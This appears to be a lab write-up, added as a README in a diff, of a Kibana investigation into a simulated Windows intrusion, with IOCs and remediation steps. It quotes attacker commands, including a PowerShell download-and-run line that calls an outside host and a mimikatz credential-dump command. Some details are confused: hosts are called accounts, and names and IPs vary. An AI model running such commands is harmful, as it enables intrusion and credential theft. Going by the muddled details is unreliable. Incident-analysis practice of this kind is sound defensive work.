@@ -1,1 +1,95 @@
-# Windows-Kibana-log-investigation
+# Windows log kibana investigation
+
+              Windows log Kibana investigation 
+
+Title: Windows log Kibana investigation
+
+Analyst: Savon Masters 
+
+Date: 12/03/2026
+
+              Summary
+              
+I got an alert for a numerical number of attacks that happened on the window network logs. I investigated to see if the alerts were accurate. 
+
+              Investigation 		
+	
+
+I looked and there were 648 logs in the set and it lasted between “June 14th 2026 8:00 pm and June 17th 6:00 pm”. I wanted to see the most amount of event codes so I looked at event.code and I started with “failed logins 4625”. 
+
+
+
+I then looked at the “failed logins 4625” events and seen that there was one IP address that had a good amount of the events, “203(.)0(.)113(.)77”. I seen that the IP address had attempted to get into the “DC01” account 15 times in under 54 seconds. It is looking like a possible password spraying attack. 
+
+
+
+
+I next looked at “succesful login 4624” events and saw two. I kept going with the DC01 login and saw that the same IP address had successfully login at “June 17th 9:15 am” on the “Irwin.t” account. I looked at other event codes that the DC01 had after 9:15 am and saw “process creation 4688” events. Inside the events there was few discovery commands ran such as “Whoami”, “net usr/domain”, “nltest /dclist:corp.local” and “powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0AA== “
+
+I afterwards looked for the “powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0AA== “ command and was educated that is used to launch powershell with no user, hide the window and encode the data in Base64. The tool cyberchef decoded the message and presented to the screen it said “Iex(New object”.  
+The attacker commanded that the system connect back to his IP address by using the command input “ Creating Scriptblock text: IEX (New-Object Net.WebClient).DownloadString('hxxp://203(.)0(.)113(.)77/u/beacon(.)ps1”. 
+
+
+
+I went to the successful login event for the “203(.)0(.)113(.)77” on the account of “FS01” and saw that the attacker login at “June 17th 9:22 am” on the account of “Irwin.t”. The command just after the login was the same command the “DC01” account had just ran. 
+
+
+
+I next looked in the network connection events from the FS01 account and saw that the attacker had queried and connected to his IP address “203(.)0(.)117(.)33” that was named “ync.cdn-telemetry(.)net”. 
+
+
+I kept looking at the FS01 events and saw another process creation event. The process that was done in the command line was “\Windows\Temp\svc32.exe sekurlsa::logonpasswords”. Collecting both the hash and information from online sources I now read that the “svc32.exe” was the “mimikatz” malware and the “sekurlsa::logonpasswords” searched the system for all credentials. The attacker created a file for the taken credentials from the system named “lsass.dmp” 
+
+
+
+
+The credentials that were stolen were then used to login the “svc_sql” account on “June 17th 9:34 am”. The attackers made special privileges assigned to the account “svc_sql”, created a new account “svc_backup”, reset the password of the account and added the account to the Administrators security group. 
+
+
+
+Now the attacker drops another malware in the command line “C:\Windows\Temp\svc.exe” called “eicar(.)com”. 
+
+
+
+
+Finally, the attacker sent in the command “Windows\Temp\archive.7z \\FS01\Finance\*” , the goal of this command is to extract the finance department files into a zip file. A network swap for the zip file to the IP address “203(.)0(.)113(.)88” was made and then the audit log was cleared right after the attacks took place.
+
+						Summary
+Working with these logs I can completely say that an attack took place. It in whole lasted from “9:15 am to 9:52 am” with accounts involved “Irwin.t”, “DC01”, “FS01”, “svc_sql”, and “svc_backup” and strategies used were password spraying, process creation, file creation. discovery,  payload dropped, encryption, command and control, exfiltration, account creation, lateral movement, and defense evasion. 
+
+						IOCS
+The “Irwin.t” account attempting to get in the “DC01” account 15 times in 54 seconds.
+The “Irwin.t” account login to the “DC01” at “June 17th 9:15 am” account after a high amount of unsuccessful attempts. 
+The “DC01” account running discovery commands after it was login on the network. 
+The “DC01” running the command “powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0AA== “ to connect back to his IP address of “203(.)0(.)113(.)77” that resolved to “ync.cdn-telemetry(.)net”. 
+The “Irwin.t” account login to the “FS01” account at “June 17th 9:22 am”. 
+The “FS01” account using one command called  “\Windows\Temp\svc32.exe sekurlsa::logonpasswords” to use the “mimikatz” malware to dump the passwords from the LSASS. 
+The mimikatz hash “EAF45BD302BD2CC34C31444B95C6D63F”.
+A file being created called “Lsass.dmp”.
+The “Irwin.t’ account login to the “svc_sql” after credentials were displayed.
+The “svc_sql” account given special privileges, creating a new account “svc_backup”, resetting the password, and adding the account to the Administrators group.
+The “FS01” account prompting the command “C:\Windows\Temp\svc.exe” with the “exicar(.)com” malware. 
+The “exicar(.)com” malware hash “44D88612FEA8A8F36DE82E1278ABB02F”.
+The “FS01” account creating the command “Windows\Temp\archive.7z \\FS01\Finance\*” to extract the finance department information to a file to go away to his domain.
+The audit log being cleared.
+
+					Recommendations 
+Reset the credentials of the “Irwin.t” account.
+Reset the credentials of the “DC01” account.
+Create a siem alert for a great numbers of login attempts in under 1 minute. 
+Create a siem alert for commands in the command line being ran that are encoded or using unsafe structure. 
+Block the IP address “203(.)0(.)113(.)77” and the domain of “ync.cdn-telementry(.)net” 
+Review if the IP address “203(.)0(.)113(.)77” is not still beaconing to the system.
+Reset the credentials of the “FS01” account. 
+Add the “mimikatz” and “exicar(.)com” malware hash to the antivirus software files. 
+Reset the credentials of all users that were placed in the Lsass dump.
+Delete the “Lsass.dmp” file.
+Reset the “svc_sql” account credentials and remove their special privileges.
+Delete the “svc_backup” account and remove from the Administrators group. 
+Have a plan if any of the finance department information gets leaked and adjust the information if need to resecured. 
+Delete the “archive.7z\finance” file. 
+
+`						Things I learned 
+The superior advantage an attacker gets if they are able to act inside of a domain account and how it messes with the system when the account is manipulated. 
+Being prepared with a plan with siem rules placed on the system to alert on attacks. 
+Being detail oriented that all the attackers actions is stated and the system is not weak now on. 
